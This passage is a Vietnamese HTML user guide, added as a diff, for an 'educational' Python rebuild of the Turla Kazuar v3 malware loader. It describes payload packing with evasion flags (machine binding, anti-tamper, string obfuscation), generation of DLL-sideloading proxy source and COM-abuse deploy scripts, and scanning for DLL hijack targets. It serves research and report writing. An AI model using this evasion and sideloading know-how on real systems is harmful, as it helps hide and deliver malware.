@@ -1,0 +1,750 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kazuar v3 Builder — Hướng Dẫn Sử Dụng</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #f8f9fa;
+  --surface: #ffffff;
+  --text: #1a1a2e;
+  --text-muted: #5a5a7a;
+  --accent: #2563eb;
+  --accent-light: #dbeafe;
+  --border: #e2e8f0;
+  --code-bg: #0f172a;
+  --code-text: #e2e8f0;
+  --success: #059669;
+  --warning: #d97706;
+  --danger: #dc2626;
+  --stage0: #7c3aed;
+  --stage1: #2563eb;
+  --stage2: #059669;
+}
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme="light"]) {
+    --bg: #0f172a; --surface: #1e293b; --text: #e2e8f0; --text-muted: #94a3b8;
+    --accent: #60a5fa; --accent-light: #1e3a5f; --border: #334155;
+    --code-bg: #020617; --code-text: #e2e8f0;
+  }
+}
+:root[data-theme="dark"] {
+  --bg: #0f172a; --surface: #1e293b; --text: #e2e8f0; --text-muted: #94a3b8;
+  --accent: #60a5fa; --accent-light: #1e3a5f; --border: #334155;
+  --code-bg: #020617; --code-text: #e2e8f0;
+  color-scheme: dark;
+}
+* { margin: 0; padding: 0; box-sizing: border-box; }
+html { scroll-behavior: smooth; }
+body {
+  font-family: 'Inter', system-ui, sans-serif;
+  background: var(--bg); color: var(--text);
+  line-height: 1.7; padding: 0 16px;
+}
+.container { max-width: 900px; margin: 0 auto; padding: 48px 0 80px; }
+h1 { font-size: 2rem; font-weight: 700; margin-bottom: 8px; text-wrap: balance; }
+h1 span { color: var(--accent); }
+.subtitle { color: var(--text-muted); font-size: 1.05rem; margin-bottom: 40px; }
+h2 {
+  font-size: 1.35rem; font-weight: 700; margin: 48px 0 16px;
+  padding-bottom: 8px; border-bottom: 2px solid var(--accent);
+  text-wrap: balance;
+}
+h3 { font-size: 1.1rem; font-weight: 600; margin: 32px 0 12px; color: var(--accent); }
+p { margin-bottom: 14px; max-width: 65ch; }
+ul { padding-left: 20px; margin-bottom: 14px; }
+li { margin-bottom: 4px; }
+a { color: var(--accent); }
+
+nav.toc {
+  background: var(--surface); border: 1px solid var(--border); border-radius: 10px;
+  padding: 20px 24px; margin-bottom: 40px;
+}
+nav.toc h2 { margin: 0 0 12px; border: none; font-size: 1rem; padding: 0; }
+nav.toc ol { padding-left: 20px; }
+nav.toc li { margin-bottom: 6px; font-size: 0.95rem; }
+
+pre {
+  background: var(--code-bg); color: var(--code-text); border-radius: 8px;
+  padding: 16px 20px; overflow-x: auto; margin: 12px 0 20px;
+  font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; line-height: 1.6;
+}
+code {
+  font-family: 'JetBrains Mono', monospace; font-size: 0.88em;
+  background: var(--accent-light); padding: 2px 6px; border-radius: 4px;
+}
+pre code { background: none; padding: 0; font-size: inherit; }
+.comment { color: #64748b; }
+.flag { color: #f59e0b; }
+.string { color: #34d399; }
+.cmd { color: #60a5fa; }
+
+table {
+  width: 100%; border-collapse: collapse; margin: 12px 0 24px;
+  font-size: 0.92rem;
+}
+th, td {
+  text-align: left; padding: 10px 14px;
+  border-bottom: 1px solid var(--border);
+}
+th { font-weight: 600; background: var(--surface); white-space: nowrap; }
+td code { font-size: 0.82em; }
+
+.card {
+  background: var(--surface); border: 1px solid var(--border); border-radius: 10px;
+  padding: 20px 24px; margin: 16px 0;
+}
+.card h4 { font-weight: 600; margin-bottom: 8px; }
+.card p:last-child { margin-bottom: 0; }
+
+.badge {
+  display: inline-block; font-size: 0.75rem; font-weight: 600;
+  padding: 2px 8px; border-radius: 4px; vertical-align: middle;
+}
+.badge-stage0 { background: var(--stage0); color: #fff; }
+.badge-stage1 { background: var(--stage1); color: #fff; }
+.badge-stage2 { background: var(--stage2); color: #fff; }
+
+.flow {
+  display: flex; align-items: center; gap: 12px; flex-wrap: wrap;
+  margin: 20px 0 24px; font-size: 0.9rem;
+}
+.flow-box {
+  background: var(--surface); border: 2px solid var(--border); border-radius: 8px;
+  padding: 10px 16px; text-align: center; font-weight: 500; min-width: 120px;
+}
+.flow-box.s0 { border-color: var(--stage0); }
+.flow-box.s1 { border-color: var(--stage1); }
+.flow-box.s2 { border-color: var(--stage2); }
+.flow-arrow { font-size: 1.2rem; color: var(--text-muted); }
+
+.test-section {
+  background: var(--surface); border: 1px solid var(--border);
+  border-left: 4px solid var(--accent); border-radius: 0 10px 10px 0;
+  padding: 20px 24px; margin: 16px 0;
+}
+.test-section h4 {
+  font-weight: 600; margin-bottom: 4px;
+  display: flex; align-items: center; gap: 8px;
+}
+.test-num {
+  background: var(--accent); color: #fff; font-size: 0.75rem;
+  width: 22px; height: 22px; border-radius: 50%;
+  display: inline-flex; align-items: center; justify-content: center;
+}
+.test-purpose { color: var(--text-muted); font-size: 0.9rem; margin-bottom: 12px; }
+
+.warning-box {
+  background: #fef3c7; border: 1px solid #fbbf24; border-radius: 8px;
+  padding: 14px 18px; margin: 16px 0; font-size: 0.92rem;
+}
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme="light"]) .warning-box { background: #422006; border-color: #92400e; }
+}
+:root[data-theme="dark"] .warning-box { background: #422006; border-color: #92400e; }
+</style>
+</head>
+<body>
+<div class="container">
+
+<h1>Kazuar v3 Builder — <span>Hướng Dẫn Sử Dụng</span></h1>
+<p class="subtitle">
+  Educational re-implementation của Kazuar v3 Loader (Turla group).<br>
+  Nguồn: Dominik Reichel (r136a1.dev) — "Command and Evade"
+</p>
+
+<nav class="toc">
+  <h2>Mục Lục</h2>
+  <ol>
+    <li><a href="#overview">Tổng quan kiến trúc</a></li>
+    <li><a href="#install">Yêu cầu &amp; cài đặt</a></li>
+    <li><a href="#subcommands">3 subcommands</a></li>
+    <li><a href="#build">Subcommand: build</a></li>
+    <li><a href="#multistage">Subcommand: multistage</a></li>
+    <li><a href="#hijack">Subcommand: hijack</a></li>
+    <li><a href="#evasion">Chi tiết Evasion Flags</a></li>
+    <li><a href="#header">Cấu trúc binary header</a></li>
+    <li><a href="#mapping">Mapping C# → Python</a></li>
+    <li><a href="#tests">Các bài test cho báo cáo</a></li>
+  </ol>
+</nav>
+
+<!-- ============================================================ -->
+<h2 id="overview">1. Tổng quan kiến trúc Kazuar v3</h2>
+
+<p>Kazuar v3 Loader hoạt động theo kiến trúc 3 stage. Builder này mô phỏng đầy đủ flow đó bằng Python:</p>
+
+<div class="flow">
+  <div class="flow-box s0"><span class="badge badge-stage0">Stage 0</span><br>Native Loader<br><small>DLL Sideloading + XOR</small></div>
+  <div class="flow-arrow">→</div>
+  <div class="flow-box s1"><span class="badge badge-stage1">Stage 1</span><br>.NET Loader<br><small>AES-256-CBC Decrypt</small></div>
+  <div class="flow-arrow">→</div>
+  <div class="flow-box s2"><span class="badge badge-stage2">Stage 2</span><br>Kazuar Backdoor<br><small>Thread Execution</small></div>
+</div>
+
+<div class="card">
+  <h4>Builder làm gì?</h4>
+  <p>Nhận file input (payload) → encrypt theo đúng pipeline của Kazuar v3 → xuất file binary + các artifact thật (C source, PowerShell script, Python loader, string table). Hỗ trợ bật/tắt từng kỹ thuật evasion riêng lẻ.</p>
+</div>
+
+<!-- ============================================================ -->
+<h2 id="install">2. Yêu cầu &amp; Cài đặt</h2>
+
+<h3>Python</h3>
+<p>Python 3.10+ (dùng <code>tuple[bytes, list[str]]</code> type hint). Không cần thư viện ngoài — builder tự implement AES nếu không có PyCryptodome.</p>
+
+<h3>Khuyến nghị (tùy chọn)</h3>
+<pre><code><span class="cmd">pip install pycryptodome</span>   <span class="comment"># AES nhanh hơn, nếu không có thì dùng pure-Python fallback</span></code></pre>
+
+<h3>Kiểm tra nhanh</h3>
+<pre><code><span class="cmd">python kazuar_builder.py --help</span></code></pre>
+
+<!-- ============================================================ -->
+<h2 id="subcommands">3. Ba Subcommands</h2>
+
+<table>
+  <tr><th>Subcommand</th><th>Chức năng</th><th>Dựa trên</th></tr>
+  <tr>
+    <td><code>build</code></td>
+    <td>Encrypt/decrypt payload với evasion flags, tạo artifact thật</td>
+    <td>Stage 1 .NET Loader (EeseOleAscaUtcent)</td>
+  </tr>
+  <tr>
+    <td><code>multistage</code></td>
+    <td>Encrypt nhiều stage với random key (independent hoặc chained)</td>
+    <td>Kiến trúc 3-stage của Kazuar v3</td>
+  </tr>
+  <tr>
+    <td><code>hijack</code></td>
+    <td>Phân tích PE file, tìm DLL có thể hijack, tạo proxy skeleton</td>
+    <td>DLL Sideloading qua HP application</td>
+  </tr>
+</table>
+
+<!-- ============================================================ -->
+<h2 id="build">4. Subcommand: build</h2>
+
+<h3>Cú pháp</h3>
+<pre><code>python kazuar_builder.py build -i &lt;input&gt; -o &lt;output&gt; [options]</code></pre>
+
+<h3>Tham số</h3>
+<table>
+  <tr><th>Tham số</th><th>Mặc định</th><th>Mô tả</th></tr>
+  <tr><td><code>-i, --input</code></td><td><em>bắt buộc</em></td><td>File payload đầu vào</td></tr>
+  <tr><td><code>-o, --output</code></td><td><em>bắt buộc</em></td><td>File output (encrypted/decrypted)</td></tr>
+  <tr><td><code>-s, --seed</code></td><td><code>2337973361</code></td><td>Seed để derive AES key/IV</td></tr>
+  <tr><td><code>-m, --mode</code></td><td><code>encrypt</code></td><td><code>encrypt</code> hoặc <code>decrypt</code></td></tr>
+  <tr><td><code>--evasion</code></td><td>—</td><td><code>enable</code>/<code>disable</code> TẤT CẢ evasion flags</td></tr>
+  <tr><td><code>--xor-obfuscation</code></td><td><code>disable</code></td><td>XOR obfuscate header</td></tr>
+  <tr><td><code>--anti-tamper</code></td><td><code>disable</code></td><td>SHA256 integrity check</td></tr>
+  <tr><td><code>--machine-binding</code></td><td><code>disable</code></td><td>Gắn seed với hostname+user+domain</td></tr>
+  <tr><td><code>--string-obfuscation</code></td><td><code>disable</code></td><td>XOR encrypt tên API → string_table.bin</td></tr>
+  <tr><td><code>--native-xor</code></td><td><code>disable</code></td><td>Lớp XOR bọc ngoài AES ciphertext</td></tr>
+  <tr><td><code>--dll-sideloading</code></td><td><code>disable</code></td><td>Tạo proxy DLL C source</td></tr>
+  <tr><td><code>--com-abuse</code></td><td><code>disable</code></td><td>Tạo COM Shell deploy script (PS1)</td></tr>
+  <tr><td><code>--thread-execution</code></td><td><code>disable</code></td><td>Tạo Python loader script</td></tr>
+  <tr><td><code>--hijack-dll</code></td><td><code>version.dll</code></td><td>DLL target cho sideloading</td></tr>
+  <tr><td><code>--deploy-path</code></td><td><code>%APPDATA%\HPPrinterService</code></td><td>Đường dẫn deploy cho COM script</td></tr>
+  <tr><td><code>--entry-class</code></td><td><code>KazuarPayload.Loader</code></td><td>Entry class cho thread execution</td></tr>
+  <tr><td><code>--entry-method</code></td><td><code>Execute</code></td><td>Entry method cho thread execution</td></tr>
+</table>
+
+<h3>Encrypt cơ bản (chỉ AES)</h3>
+<pre><code><span class="cmd">python kazuar_builder.py build</span> -i payload.bin -o packed.bin --seed <span class="string">"2337973361"</span></code></pre>
+
+<h3>Encrypt với tất cả evasion + tạo artifact</h3>
+<pre><code><span class="cmd">python kazuar_builder.py build</span> -i payload.bin -o packed.bin --seed <span class="string">"myseed"</span> <span class="flag">--evasion enable</span></code></pre>
+<p>Khi <code>--evasion enable</code>, builder tạo ra các file thật trong cùng thư mục output:</p>
+<table>
+  <tr><th>File</th><th>Nội dung</th></tr>
+  <tr><td><code>string_table.bin</code></td><td>Binary XOR-encoded string table với CRC32 checksum</td></tr>
+  <tr><td><code>proxy_version.c</code></td><td>Compilable C source — proxy DLL với pragma export, embedded AES key/IV, DllMain + CreateThread</td></tr>
+  <tr><td><code>deploy_com.ps1</code></td><td>PowerShell script dùng Shell.Application COM để tạo folder qua explorer.exe</td></tr>
+  <tr><td><code>loader.py</code></td><td>Standalone Python loader — decrypt + thread execution với embedded config</td></tr>
+</table>
+
+<h3>Decrypt</h3>
+<pre><code><span class="cmd">python kazuar_builder.py build</span> -i packed.bin -o unpacked.bin -m decrypt --seed <span class="string">"2337973361"</span></code></pre>
+
+<h3>Pipeline mã hóa (chi tiết)</h3>
+<pre><code><span class="comment"># Encrypt pipeline (giống Kazuar v3):</span>
+Plaintext
+  → Raw Deflate (zlib, wbits=-15)
+  → PKCS7 Pad (16 bytes block)
+  → AES-256-CBC (Key=SHA256(seed), IV=MD5(seed))
+  → [nếu native_xor] Three-key running XOR
+  → [nếu anti_tamper] SHA256 hash → header
+  → [nếu xor_obfuscation] XOR obfuscate header
+  → KZ3B header + ciphertext</code></pre>
+
+<!-- ============================================================ -->
+<h2 id="multistage">5. Subcommand: multistage</h2>
+
+<p>Mô phỏng kiến trúc 3-stage của Kazuar v3. Mỗi stage được encrypt với random key riêng (thay vì seed cố định). Có 2 chế độ:</p>
+
+<div class="card">
+  <h4>Independent mode</h4>
+  <p>Mỗi stage encrypt riêng, key lưu trong <code>manifest.json</code>. Compromise 1 stage không ảnh hưởng stage khác.</p>
+</div>
+<div class="card">
+  <h4>Chained mode</h4>
+  <p>Key của stage N+1 được nhúng vào cuối stage N. Chỉ cần key của stage 0 để unlock toàn bộ — giống cách Kazuar v3 loader thực sự hoạt động.</p>
+</div>
+
+<h3>Encrypt nhiều stage (independent)</h3>
+<pre><code><span class="cmd">python kazuar_builder.py multistage</span> -i stage0.bin stage1.bin stage2.bin -o encrypted/</code></pre>
+
+<h3>Encrypt nhiều stage (chained)</h3>
+<pre><code><span class="cmd">python kazuar_builder.py multistage</span> -i stage0.bin stage1.bin stage2.bin -o encrypted/ <span class="flag">--chain</span></code></pre>
+
+<h3>Decrypt</h3>
+<pre><code><span class="cmd">python kazuar_builder.py multistage</span> -i encrypted/ -o decrypted/ -m decrypt</code></pre>
+
+<h3>Output</h3>
+<pre><code>encrypted/
+├── manifest.json      <span class="comment"># Chứa key/iv, mode, số stage</span>
+├── stage_0.enc        <span class="comment"># Stage 0 đã encrypt</span>
+├── stage_1.enc        <span class="comment"># Stage 1 đã encrypt</span>
+└── stage_2.enc        <span class="comment"># Stage 2 đã encrypt</span></code></pre>
+
+<!-- ============================================================ -->
+<h2 id="hijack">6. Subcommand: hijack</h2>
+
+<p>Phân tích PE file (EXE hoặc DLL) để tìm DLL có thể bị hijack. Dựa trên cách Kazuar v3 sử dụng HP FutureSmart application để sideload <code>hpbprndiLOC.dll</code>.</p>
+
+<h3>Phân tích DLL hijack candidates</h3>
+<pre><code><span class="cmd">python kazuar_builder.py hijack</span> -i target.exe</code></pre>
+<p>Output sẽ liệt kê: PE info, tất cả imported DLLs + functions, DLLs có thể hijack (không nằm trong KnownDLLs), mức độ risk.</p>
+
+<h3>Tạo proxy DLL skeleton</h3>
+<pre><code><span class="cmd">python kazuar_builder.py hijack</span> -i original.dll --proxy proxy.c</code></pre>
+
+<h3>Điều kiện DLL Hijack</h3>
+<table>
+  <tr><th>Điều kiện</th><th>Giải thích</th></tr>
+  <tr><td>EXE load DLL bằng tên</td><td><code>LoadLibrary("target.dll")</code> — không full path</td></tr>
+  <tr><td>DLL không trong KnownDLLs</td><td>kernel32, ntdll, user32… được cache bởi SMSS → không hijack được</td></tr>
+  <tr><td>EXE có chữ ký số</td><td>Bypass AppLocker/WDAC, tăng trust level</td></tr>
+  <tr><td>Proxy export đúng functions</td><td>Forward calls sang DLL gốc (DLL proxying)</td></tr>
+  <tr><td>EXE không dùng bảo vệ</td><td>SetDefaultDllDirectories, LOAD_LIBRARY_SEARCH_SYSTEM32…</td></tr>
+</table>
+
+<!-- ============================================================ -->
+<h2 id="evasion">7. Chi tiết Evasion Flags</h2>
+
+<table>
+  <tr><th>Flag</th><th>Kỹ thuật gốc (Kazuar v3)</th><th>Re-implementation</th></tr>
+  <tr>
+    <td><code>--xor-obfuscation</code></td>
+    <td>CorrypanEncalle → GenermprveVennoli</td>
+    <td>XOR obfuscate header bằng AES key — che giấu magic bytes "KZ3B"</td>
+  </tr>
+  <tr>
+    <td><code>--anti-tamper</code></td>
+    <td>MVID anti-tamper (StackFrame + MVID)</td>
+    <td>SHA256 hash của ciphertext lưu trong header, extract sẽ verify trước khi decrypt</td>
+  </tr>
+  <tr>
+    <td><code>--machine-binding</code></td>
+    <td>3 bool flags trong EeseOleAscaUtcent</td>
+    <td>seed = hostname + username + domain + base_seed → chỉ decrypt trên đúng máy gốc</td>
+  </tr>
+  <tr>
+    <td><code>--string-obfuscation</code></td>
+    <td>Tên API .NET bị mã hóa thành mảng int[]</td>
+    <td>XOR encrypt 11 strings nhạy cảm → binary string_table.bin với CRC32</td>
+  </tr>
+  <tr>
+    <td><code>--native-xor</code></td>
+    <td>Three-key running XOR (hpbprndiLOC.dll)</td>
+    <td>Bọc AES ciphertext bằng lớp XOR — thay đổi entropy profile</td>
+  </tr>
+  <tr>
+    <td><code>--dll-sideloading</code></td>
+    <td>HP FutureSmart load hpbprndiLOC.dll</td>
+    <td>Tạo file C source: proxy DLL với pragma export, embedded AES key, DllMain</td>
+  </tr>
+  <tr>
+    <td><code>--com-abuse</code></td>
+    <td>IShellDispatch qua explorer.exe</td>
+    <td>Tạo PS1 script dùng Shell.Application COM để tạo folder "hợp pháp"</td>
+  </tr>
+  <tr>
+    <td><code>--thread-execution</code></td>
+    <td>CreateThread trong EeseOleAscaUtcent</td>
+    <td>Tạo Python loader: decrypt + chạy payload trên thread riêng</td>
+  </tr>
+</table>
+
+<!-- ============================================================ -->
+<h2 id="header">8. Cấu trúc Binary Header (45 bytes)</h2>
+
+<pre><code>Offset  Size  Nội dung
+──────  ────  ─────────────────────────────
+0x00    4B    Magic: "KZ3B" (0x4B5A3342)
+0x04    2B    Flags (bitfield, little-endian)
+              bit 0: xor_obfuscation
+              bit 1: anti_tamper
+              bit 2: machine_binding
+              bit 3: string_obfuscation
+              bit 4: native_xor
+              bit 5: dll_sideloading
+              bit 6: com_abuse
+              bit 7: thread_execution
+0x06    4B    Original size (little-endian uint32)
+0x0A    32B   Integrity hash (SHA256, hoặc 0x00*32 nếu tắt)
+0x2A    3B    XOR keys (k1, k2, k3) — 0x00 nếu tắt native_xor
+0x2D    ...   AES-256-CBC ciphertext (có thể bọc XOR)</code></pre>
+
+<!-- ============================================================ -->
+<h2 id="mapping">9. Mapping C# (Obfuscated) → Python</h2>
+
+<table>
+  <tr><th>C# Class</th><th>Chức năng</th><th>Python function</th></tr>
+  <tr><td><code>SetelpSvonseluee</code></td><td>PRF constants</td><td><code>GLOBAL_KEY, C1, C2, C3</code></td></tr>
+  <tr><td><code>GenermprveVennoli</code></td><td>PRF keystream</td><td><code>prf_keystream()</code></td></tr>
+  <tr><td><code>OpanduplldGessegeq</code></td><td>XOR decrypt string</td><td><code>xor_decrypt_string()</code></td></tr>
+  <tr><td><code>CorrypanEncalle</code></td><td>XOR encrypt wrapper</td><td><code>xor_encrypt_string()</code></td></tr>
+  <tr><td><code>WingmitDiokonem</code></td><td>SHA256 → AES Key</td><td><code>derive_key()</code></td></tr>
+  <tr><td><code>StcmbecconRssbjecti</code></td><td>MD5 → AES IV</td><td><code>derive_iv()</code></td></tr>
+  <tr><td><code>SertyRetsSiss</code></td><td>AES setup</td><td><code>aes_cbc_encrypt/decrypt()</code></td></tr>
+  <tr><td><code>GaldpadngiPoro</code></td><td>Encrypt pipeline</td><td><code>encrypt_payload()</code></td></tr>
+  <tr><td><code>EeseOleAscaUtcent</code></td><td>Entry point + evasion</td><td><code>build_payload()</code></td></tr>
+  <tr><td><code>hpbprndiLOC.dll</code></td><td>Native XOR layer</td><td><code>native_xor_three_key()</code></td></tr>
+</table>
+
+<!-- ============================================================ -->
+<h2 id="tests">10. Các Bài Test (dùng cho báo cáo)</h2>
+
+<div class="warning-box">
+  Tất cả test dưới đây có thể chạy trực tiếp trên Windows/Linux/macOS. Copy lệnh, chạy trong terminal, và dùng output làm minh chứng trong báo cáo. Chạy từ thư mục chứa <code>kazuar_builder.py</code>.
+</div>
+
+<!-- Test 1 -->
+<div class="test-section">
+  <h4><span class="test-num">1</span> Encrypt/Decrypt cơ bản — Roundtrip test</h4>
+  <p class="test-purpose">Chứng minh pipeline AES-256-CBC + Deflate hoạt động đúng. Payload sau encrypt → decrypt phải khớp byte-for-byte.</p>
+
+<pre><code><span class="comment"># Tạo payload test</span>
+<span class="cmd">python</span> -c "open('test_payload.bin','wb').write(b'Hello Kazuar v3 - Educational POC payload data')"
+
+<span class="comment"># Encrypt</span>
+<span class="cmd">python kazuar_builder.py build</span> -i test_payload.bin -o test_encrypted.bin --seed <span class="string">"test_seed_123"</span>
+
+<span class="comment"># Decrypt</span>
+<span class="cmd">python kazuar_builder.py build</span> -i test_encrypted.bin -o test_decrypted.bin -m decrypt --seed <span class="string">"test_seed_123"</span>
+
+<span class="comment"># So sánh</span>
+<span class="cmd">python</span> -c "
+a = open('test_payload.bin','rb').read()
+b = open('test_decrypted.bin','rb').read()
+print(f'Original:  {len(a)} bytes')
+print(f'Decrypted: {len(b)} bytes')
+print(f'Match: {a == b}')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> <code>Match: True</code></p>
+</div>
+
+<!-- Test 2 -->
+<div class="test-section">
+  <h4><span class="test-num">2</span> Evasion Flags — Tạo artifact thật</h4>
+  <p class="test-purpose">Chứng minh builder tạo ra các file thật (C source, PS1 script, Python loader, string table) khi bật evasion.</p>
+
+<pre><code><span class="comment"># Encrypt với tất cả evasion bật</span>
+<span class="cmd">mkdir</span> test_output
+<span class="cmd">python kazuar_builder.py build</span> -i test_payload.bin -o test_output/packed.bin ^
+    --seed <span class="string">"evasion_test"</span> <span class="flag">--evasion enable</span>
+
+<span class="comment"># Kiểm tra các file được tạo ra</span>
+<span class="cmd">python</span> -c "
+import os
+for f in sorted(os.listdir('test_output')):
+    size = os.path.getsize(os.path.join('test_output', f))
+    print(f'  {f:30s} {size:>6} bytes')
+"
+
+<span class="comment"># Xem đầu file proxy DLL C source</span>
+<span class="cmd">python</span> -c "
+with open('test_output/proxy_version.c') as f:
+    for i, line in enumerate(f):
+        if i >= 20: break
+        print(line, end='')
+"
+
+<span class="comment"># Decrypt verify roundtrip</span>
+<span class="cmd">python kazuar_builder.py build</span> -i test_output/packed.bin -o test_output/unpacked.bin ^
+    -m decrypt --seed <span class="string">"evasion_test"</span></code></pre>
+  <p><strong>Kết quả mong đợi:</strong> Thư mục chứa <code>packed.bin</code>, <code>string_table.bin</code>, <code>proxy_version.c</code>, <code>deploy_com.ps1</code>, <code>loader.py</code>.</p>
+</div>
+
+<!-- Test 3 -->
+<div class="test-section">
+  <h4><span class="test-num">3</span> Anti-Tamper — Phát hiện file bị sửa đổi</h4>
+  <p class="test-purpose">Chứng minh cơ chế integrity check (tương tự MVID anti-tamper). Sửa 1 byte trong ciphertext → extract báo lỗi.</p>
+
+<pre><code><span class="comment"># Encrypt với anti-tamper</span>
+<span class="cmd">python kazuar_builder.py build</span> -i test_payload.bin -o tamper_test.bin ^
+    --seed <span class="string">"tamper_seed"</span> <span class="flag">--anti-tamper enable</span>
+
+<span class="comment"># Sửa 1 byte (tại offset 50)</span>
+<span class="cmd">python</span> -c "
+data = bytearray(open('tamper_test.bin','rb').read())
+data[50] ^= 0xFF
+open('tamper_modified.bin','wb').write(data)
+print('Modified 1 byte at offset 50')
+"
+
+<span class="comment"># Decrypt file gốc (thành công)</span>
+<span class="cmd">python kazuar_builder.py build</span> -i tamper_test.bin -o tamper_ok.bin ^
+    -m decrypt --seed <span class="string">"tamper_seed"</span>
+
+<span class="comment"># Decrypt file bị sửa (phải báo lỗi)</span>
+<span class="cmd">python kazuar_builder.py build</span> -i tamper_modified.bin -o tamper_fail.bin ^
+    -m decrypt --seed <span class="string">"tamper_seed"</span></code></pre>
+  <p><strong>Kết quả mong đợi:</strong> File gốc → decrypt OK. File bị sửa → <code>Integrity check FAILED</code>.</p>
+</div>
+
+<!-- Test 4 -->
+<div class="test-section">
+  <h4><span class="test-num">4</span> Machine Binding — Payload gắn với máy</h4>
+  <p class="test-purpose">Chứng minh machine binding (giống 3 bool flags trong EeseOleAscaUtcent). Payload chỉ decrypt trên đúng máy.</p>
+
+<pre><code><span class="comment"># Encrypt với machine-binding</span>
+<span class="cmd">python kazuar_builder.py build</span> -i test_payload.bin -o machine_bound.bin ^
+    --seed <span class="string">"bound_seed"</span> <span class="flag">--machine-binding enable</span>
+
+<span class="comment"># Decrypt trên cùng máy (thành công)</span>
+<span class="cmd">python kazuar_builder.py build</span> -i machine_bound.bin -o machine_ok.bin ^
+    -m decrypt --seed <span class="string">"bound_seed"</span> <span class="flag">--machine-binding enable</span>
+
+<span class="comment"># Xem machine ID</span>
+<span class="cmd">python</span> -c "
+import platform, os
+from getpass import getuser
+mid = platform.node() + getuser() + os.environ.get('USERDOMAIN','')
+print(f'Machine ID: {mid}')
+print(f'Effective seed: {mid}bound_seed')
+print('Trên máy khác → machine_id khác → key khác → decrypt thất bại')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> Decrypt thành công trên cùng máy. Trên máy khác → key sai → thất bại.</p>
+</div>
+
+<!-- Test 5 -->
+<div class="test-section">
+  <h4><span class="test-num">5</span> String Obfuscation — XOR encrypt tên API</h4>
+  <p class="test-purpose">Chứng minh obfuscation tên API (giống CorrypanEncalle → GenermprveVennoli). Tên bị mã hóa thành mảng int[].</p>
+
+<pre><code><span class="cmd">python</span> -c "
+import sys; sys.path.insert(0, '.')
+from kazuar_builder import xor_encrypt_string, xor_decrypt_string
+from kazuar_builder import _build_string_table, decode_string_table
+
+# XOR encrypt/decrypt single string
+original = 'System.Security.Cryptography.SHA256'
+encoded, length = xor_encrypt_string(original)
+decrypted = xor_decrypt_string(encoded, length)
+print(f'Original:  {original}')
+print(f'Encoded:   {encoded[:5]}... ({len(encoded)} ints)')
+print(f'Decoded:   {decrypted}')
+print(f'Match:     {original == decrypted}')
+print()
+
+# String table
+api_names = ['SHA256', 'MD5', 'RijndaelManaged', 'ComputeHash', 'Create', 'Key', 'IV']
+table = _build_string_table(api_names)
+decoded = decode_string_table(table)
+print(f'Table: {len(table)} bytes, {len(api_names)} strings')
+for idx, name in decoded.items():
+    status = 'OK' if name == api_names[idx] else 'FAIL'
+    print(f'  [{idx}] {name} — {status}')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> Tất cả strings sau encode → decode phải khớp.</p>
+</div>
+
+<!-- Test 6 -->
+<div class="test-section">
+  <h4><span class="test-num">6</span> Native XOR — Three-key running XOR</h4>
+  <p class="test-purpose">Chứng minh lớp XOR bọc ngoài AES (giống hpbprndiLOC.dll). Hàm symmetric: encrypt = decrypt.</p>
+
+<pre><code><span class="cmd">python</span> -c "
+import sys; sys.path.insert(0, '.')
+from kazuar_builder import native_xor_three_key
+
+data = b'AES ciphertext placeholder data for XOR test'
+k1, k2, k3 = 85, 170, 51
+
+encrypted = native_xor_three_key(data, k1, k2, k3)
+decrypted = native_xor_three_key(encrypted, k1, k2, k3)
+
+print(f'Original:  {data[:30]}...')
+print(f'XOR keys:  ({k1}, {k2}, {k3})')
+print(f'Encrypted: {encrypted[:10].hex()}')
+print(f'Decrypted: {decrypted[:30]}...')
+print(f'Match:     {data == decrypted}')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> <code>Match: True</code>. Bytes thay đổi sau XOR.</p>
+</div>
+
+<!-- Test 7 -->
+<div class="test-section">
+  <h4><span class="test-num">7</span> Multi-stage Independent — Random key per stage</h4>
+  <p class="test-purpose">Encrypt nhiều stage với random key riêng. Mỗi stage có key độc lập, lưu trong manifest.json.</p>
+
+<pre><code><span class="comment"># Tạo 3 stage giả lập</span>
+<span class="cmd">python</span> -c "
+open('s0.bin','wb').write(b'Stage 0: Native Loader - XOR decrypt')
+open('s1.bin','wb').write(b'Stage 1: .NET Loader - AES decrypt')
+open('s2.bin','wb').write(b'Stage 2: Kazuar Backdoor payload')
+"
+
+<span class="comment"># Encrypt (independent)</span>
+<span class="cmd">python kazuar_builder.py multistage</span> -i s0.bin s1.bin s2.bin -o ms_enc/
+
+<span class="comment"># Xem manifest</span>
+<span class="cmd">python</span> -c "
+import json
+m = json.load(open('ms_enc/manifest.json'))
+print(f'Mode: {m[\"mode\"]}')
+for s in m['stages']:
+    print(f'  Stage {s[\"index\"]}: key={s[\"key\"][:16]}...')
+"
+
+<span class="comment"># Decrypt và verify</span>
+<span class="cmd">python kazuar_builder.py multistage</span> -i ms_enc/ -o ms_dec/ -m decrypt
+<span class="cmd">python</span> -c "
+for i in range(3):
+    a = open(f's{i}.bin','rb').read()
+    b = open(f'ms_dec/stage_{i}.dec','rb').read()
+    print(f'Stage {i}: match={a==b}')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> 3 stage đều match. Manifest chứa 3 key riêng biệt.</p>
+</div>
+
+<!-- Test 8 -->
+<div class="test-section">
+  <h4><span class="test-num">8</span> Multi-stage Chained — Giống flow Kazuar v3</h4>
+  <p class="test-purpose">Key stage N+1 nhúng trong stage N. Giống Kazuar v3: Stage 0 decrypt → lấy key Stage 1 → decrypt tiếp.</p>
+
+<pre><code><span class="comment"># Encrypt (chained)</span>
+<span class="cmd">python kazuar_builder.py multistage</span> -i s0.bin s1.bin s2.bin -o ms_chain/ <span class="flag">--chain</span>
+
+<span class="comment"># Xem manifest (chỉ key stage 0)</span>
+<span class="cmd">python</span> -c "
+import json
+m = json.load(open('ms_chain/manifest.json'))
+print(f'Mode: {m[\"mode\"]}')
+print(f'Entry key (stage 0): {m[\"stages\"][0][\"key\"][:16]}...')
+"
+
+<span class="comment"># Decrypt và verify</span>
